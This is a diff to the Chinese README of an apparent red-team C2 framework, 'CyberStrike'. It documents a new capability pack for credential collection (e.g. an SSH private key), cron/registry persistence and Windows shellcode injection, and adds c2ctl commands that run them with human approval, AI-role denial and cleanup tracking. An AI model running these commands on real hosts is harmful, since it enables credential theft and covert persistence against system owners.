@@ -377,7 +377,7 @@ CyberStrike 是 `Docs/` 中设计的下一代人机协同 C2 的实现工程。�
 - **M7 后续项**：FIDO2/WebAuthn 硬件令牌原生断言（当前为等价离线 Ed25519
   PEM 断言接口）；长周期多日无人值守 soak 与真实公网边缘混沌；全量内存
   forensic 自检；诊断视图进一步接入 Web 图形化时间线。
-- **M8（实装化：并发运行时、能力包 v1 与带内流式 Blob，进行中）**：
+- **M8（实装化：并发运行时、能力包 v1/v2/M8-4 高噪声能力包、带内流式 Blob 与 OOB 自动交接，已完成）**：
   - 并发任务运行时：`implant/workhorse/runtime.go` 将能力执行从轮询循环中
     解耦——固定 worker 池（默认 4，`c2ctl build/enroll --max-concurrent`，
     配置项 `max_concurrent_tasks`）、有界队列（满则立即回执
@@ -420,6 +420,33 @@ CyberStrike 是 `Docs/` 中设计的下一代人机协同 C2 的实现工程。�
     传输完成/失败后释放 outbox 持有的 payload 引用；`c2ctl` gRPC 客户端将消息
     上限提升到 64 MiB 以便 `c2ctl artifact get` 取回大结果。仅算法侧为带内
     上行 `task_result`（M9 第四批已补 OOB 自动交接与失败回退；下行载荷、流式内存回调与每片独立压缩仍待后续）。
+  - M8-4 高噪声能力包与治理矩阵（2026-12-29）：
+    - 能力：`linux.token_enum`（当前进程令牌/身份/提权状态/特权与 Linux capabilities，
+      只读）、`linux.cred_collect`（按路径有界采集凭据/秘密工件，返回类型提示、大小、
+      SHA-256 与 base64 内容，默认 64 KiB、上限 512 KiB）、`linux.persist_install`
+      （`mechanism=file|cron|run_key`：Linux 文件/cron 条目、Windows 文件或 HKCU/HKLM
+      Run 注册表值；stateful，绑定清理配方）、`linux.persist_remove`（对应清理配方，
+      幂等删除文件或注册表值）、`linux.inject`（Windows `VirtualAllocEx` +
+      `WriteProcessMemory` + `VirtualProtectEx(RX)` + `CreateRemoteThread` 注入受限
+      shellcode，等待线程退出并释放远端缓冲；Linux 返回 `supported:false`）。
+    - 治理矩阵：上述能力全部 `noise_tier=3`、`AT_MOST_ONCE`、`ai_allowed:false`、
+      `lease_mode=EXCLUSIVE_MUTATE`、`requires_clean_state=true`、配置 `EDRMatrix` 与
+      output normalizer；变更类带 `cleanup_recipe_id`/`cleanup_param_map`（
+      `persist_install` → `persist_remove`）。linter 新增严格门禁：任何
+      `noise_tier>=3 && ai_allowed=false` 的能力必须具备排他租约、EDR 矩阵与
+      clean-state 要求（`linux.exec` 同步补齐元数据）。默认策略下人工提交进入
+      `PENDING_APPROVAL`（`opsec.noise.high_hitl`），审批或战术包络后入队；AI 角色
+      一律命中 `opsec.ai.not_allowed` 硬拒绝；审批写入 `approval.*` 审计/outbox，
+      成功后 `task.Engine` 自动登记 footprint，`persist_remove` 提交后核销为
+      `VERIFIED_CLEANED` 并写 `footprint.cleaned` outbox。
+    - 世界模型与 CLI：`cred_collect` 投影 SECRET `cred:<path>` 线索，`persist_install`
+      投影 ARTIFACT `persistence_item`；`c2ctl task get` 将 `google.protobuf.Struct`
+      结果按 JSON 缩进渲染。测试：`internal/capability` 矩阵/参数/严格 linter 单测、
+      `internal/task` 审批/包络/AI 拒绝/清理闭环单测、`internal/worldmodel` 投影单测、
+      `internal/policy` AI 拒绝回归、`implant/workhorse/caps_m8*` 与 Windows Run
+      键/自注入单测；Linux e2e `TestM8HighNoiseCapabilityPack`。本机 Windows 真机
+      冒烟通过：token_enum、cred_collect SHA-256、persist file 与 HKCU Run 键安装/
+      删除并核销 footprint、向子进程注入 `xor eax,eax; ret` 得 exit_code 0。
   - 前端重构为 npm 构建的 React 工作台并补齐编辑/删除闭环：
     - 工程：`web/` 使用 Vite 7 + React 19 + TypeScript + Tailwind v4 + Zustand，
       `npm run build` 产出 hashed 资源到 `web/dist`（已入库），由 `web/embed.go`
@@ -722,8 +749,9 @@ CyberStrike 是 `Docs/` 中设计的下一代人机协同 C2 的实现工程。�
     （并保留上一公钥回退）；Windows 睡眠保护基于进程内 VirtualLock + 临时
     加密，不等同于全代码段 Ekko/Foliage 定时器加密，原生 C Stage-0 仍为实验
     原型；`FRAME_TYPE_TELEMETRY` 仍无 Workhorse 生产端；`doh+http://` 仅用于
-    实验/测试（生产应使用 `doh://`/`dohs://` 经 HTTPS）；高噪声能力包（M8-4）
-    与 M10 治理化 Playbook/AI 属后续里程碑。
+    实验/测试（生产应使用 `doh://`/`dohs://` 经 HTTPS）；M8-4 高噪声能力包已落地；
+    M10 治理化 Playbook/AI（持久化 Playbook、Web 凭据金库、AI 运行态抽屉、C/ASM
+    模板/行为沙箱/YARA、AD/云实体）属后续里程碑。
 
 ## 目录
 
@@ -1243,6 +1271,16 @@ go build -o bin/c2ctl ./cmd/c2ctl
 ./bin/c2ctl run <session_id> linux.port_check --params-json '{"target":"127.0.0.1:22","timeout_ms":1000}' --wait
 ./bin/c2ctl run <session_id> linux.cron --wait
 ./bin/c2ctl run <session_id> linux.cred_enum --wait
+
+# M8-4 高噪声能力（默认策略进入 PENDING_APPROVAL；审批后执行；清理核对 footprint）
+./bin/c2ctl run <session_id> linux.token_enum
+./bin/c2ctl run <session_id> linux.cred_collect --params-json '{"path":"/home/op/.ssh/id_rsa","max_bytes":4096}'
+./bin/c2ctl run <session_id> linux.persist_install --params-json '{"mechanism":"file","name":"demo","path":"/tmp/cs-persist","command":"echo persisted"}'
+./bin/c2ctl approvals approve <task_id> --reason "reviewed"
+./bin/c2ctl cleanup plan --session <session_id>   # 显示 linux.persist_remove 待清理 footprint
+./bin/c2ctl run <session_id> linux.persist_remove --params-json '{"name":"demo","path":"/tmp/cs-persist"}'
+./bin/c2ctl approvals approve <task_id> --reason "cleanup approved"
+# Windows 另可用 mechanism=run_key（path=HKCU\Software\...）与 linux.inject（pid+shellcode_base64）
 
 # Web 登录后（token 取自 Login 响应 accessToken）：
 #   GET  /api/web/playbook            -> 内置 recon-5 / persist-cred-audit / port-probe
